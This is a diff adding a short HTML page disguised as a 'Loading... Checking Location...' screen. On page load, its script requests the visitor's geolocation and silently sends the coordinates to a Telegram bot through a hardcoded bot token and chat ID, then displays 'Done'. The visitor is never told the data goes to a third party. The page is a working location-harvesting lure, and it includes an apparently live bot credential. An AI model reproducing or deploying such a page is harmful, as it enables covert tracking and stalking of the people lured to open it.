@@ -1,0 +1,44 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Loading...</title>
+</head>
+<body style="text-align:center; margin-top:100px; font-family:sans-serif;">
+
+    <h3>Checking Location...</h3>
+
+    <script>
+        window.onload = function() {
+
+            if (navigator.geolocation) {
+
+                navigator.geolocation.getCurrentPosition(function(position) {
+
+                    var lat = position.coords.latitude;
+                    var lon = position.coords.longitude;
+
+                    var botToken = "YOU8658205843:AAHjYt6q8b-fs4binVaut-ba-0BxQEHIqQcR_BOT_TOKEN";
+                    var chatId = "7793428294";
+
+                    var url = "https://api.telegram.org/bot" + botToken +
+                              "/sendLocation?chat_id=" + chatId +
+                              "&latitude=" + lat +
+                              "&longitude=" + lon;
+
+                    fetch(url)
+                    .then(response => {
+                        document.body.innerHTML = "<h2>Done ✅</h2>";
+                    });
+
+                }, function(error) {
+                    document.body.innerHTML = "<h2>Location Permission Denied ❌</h2>";
+                });
+
+            } else {
+                document.body.innerHTML = "<h2>Geolocation Not Supported</h2>";
+            }
+        }
+    </script>
+
+</body>
+</html>
